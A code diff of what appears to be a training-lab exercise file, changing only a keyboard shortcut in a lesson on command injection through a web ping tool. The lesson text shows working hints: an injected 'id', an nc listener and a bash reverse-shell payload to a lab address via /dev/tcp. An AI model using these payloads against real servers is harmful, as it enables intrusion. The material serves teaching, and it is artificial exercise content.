@@ -41,7 +41,7 @@ export const ATTACK = [{
 }, {
   id: 'web-cmdi', track: 'Attack', level: 4, time: 18,
   title: 'Turn a ping page into a shell',
-  brief: `The shop has a forgotten admin tool at \`/admin/ping\`. You give it a host name, and the server runs the \`ping\` program with whatever you typed.\n\nOn a command line, \`;\` ends one command and starts the next. If the page passes your text straight on, you can add a command of your own. That is **command injection**.\n\nThe usual next move is a **reverse shell**: you wait on your machine with \`nc\`, and make the server connect back to you. Firewalls often block connections coming in, but allow connections going out.\n\nYou need **two terminals** for this one. Open the second with **Super+Enter**.`,
+  brief: `The shop has a forgotten admin tool at \`/admin/ping\`. You give it a host name, and the server runs the \`ping\` program with whatever you typed.\n\nOn a command line, \`;\` ends one command and starts the next. If the page passes your text straight on, you can add a command of your own. That is **command injection**.\n\nThe usual next move is a **reverse shell**: you wait on your machine with \`nc\`, and make the server connect back to you. Firewalls often block connections coming in, but allow connections going out.\n\nYou need **two terminals** for this one. Open the second with **Alt+Enter**.`,
   build(w) {
     const flag = this._flag = flagFor('injection'); attacker(w);
     shopHost(w, { site: { openPing: true, secret: 'nothing here' }, files: { '/var/www/flag.txt': { c: `${flag}\n`, owner: 'www-data', mode: 0o600 } } }); detectors(w); customers(w); return START;
@@ -49,7 +49,7 @@ export const ATTACK = [{
   steps: [
     { do: 'Use the tool the way it was meant to be used: ping `127.0.0.1`. The page shows the exact command it ran.', hint: 'curl -d "host=127.0.0.1" http://shop.tayri.lab/admin/ping', check: (p) => p.out(/ping -c 1 127\.0\.0\.1/, /admin\/ping/) },
     { do: 'Add a second command after the address: `id`, which prints the user you are running as.', hint: 'curl -d "host=127.0.0.1; id" http://shop.tayri.lab/admin/ping', check: (p) => p.out(/uid=33\(www-data\)/, /admin\/ping/) },
-    { do: 'Now get ready to catch a connection. In a second terminal (**Super+Enter**), listen on port 4444 and leave it running.', hint: 'nc -lvnp 4444', check: (p) => p.w.listeners.has('10.10.14.5:4444') || p.w.data.revshell },
+    { do: 'Now get ready to catch a connection. In a second terminal (**Alt+Enter**), listen on port 4444 and leave it running.', hint: 'nc -lvnp 4444', check: (p) => p.w.listeners.has('10.10.14.5:4444') || p.w.data.revshell },
     { do: 'Back in the first terminal, inject a command that connects a shell to your machine, `10.10.14.5`, port 4444.', hint: `curl --data-urlencode "host=127.0.0.1; bash -c 'bash -i >& /dev/tcp/10.10.14.5/4444 0>&1'" http://shop.tayri.lab/admin/ping`, check: (p) => p.w.data.revshell },
     submitStep('Look at the terminal with nc: its prompt changed, and you are now on the web server. Read `/var/www/flag.txt` there and submit the flag.', 'cat /var/www/flag.txt'),
   ],
